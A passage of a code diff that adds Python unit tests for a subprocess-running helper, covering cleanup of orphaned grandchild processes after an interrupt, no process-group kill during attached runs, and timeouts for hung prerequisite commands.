+            gpid = int(pidfile.read_text())
+            for _ in range(100):  # init reaps the orphaned grandchild
+                try:
+                    os.kill(gpid, 0)
+                except ProcessLookupError:
+                    break
+                time.sleep(0.05)
+            else:
+                self.fail(f"grandchild {gpid} survived the interrupt")
+        finally:
+            if gpid:
+                with contextlib.suppress(OSError):
+                    os.kill(gpid, signal.SIGKILL)
+        self.assertIs(subprocess.Popen.communicate, real)
+
+    def test_an_interrupt_during_an_attached_run_does_not_killpg(self):
+        with mock.patch.object(hm.os, "killpg") as killpg, \
+                mock.patch.object(subprocess.Popen, "wait", side_effect=KeyboardInterrupt):
+            with self.assertRaises(KeyboardInterrupt):
+                hm.run_bounded(["true"], 5, attached=True)
+        killpg.assert_not_called()
+
+    def test_a_hung_requires_times_out_without_the_tty(self):
+        row = {"id": "hang", "requires": [["sh", "-c", "sleep 600"]]}
+        t0 = time.monotonic()
+        with mock.patch.object(hm, "REQUIRES_TIMEOUT", 0.5):
+            with self.assertRaises(SystemExit) as e:
+                hm.run_requires(row)
+        self.assertLess(time.monotonic() - t0, 10)
+        self.assertIn("timed out", str(e.exception))
 
 
 if __name__ == "__main__":
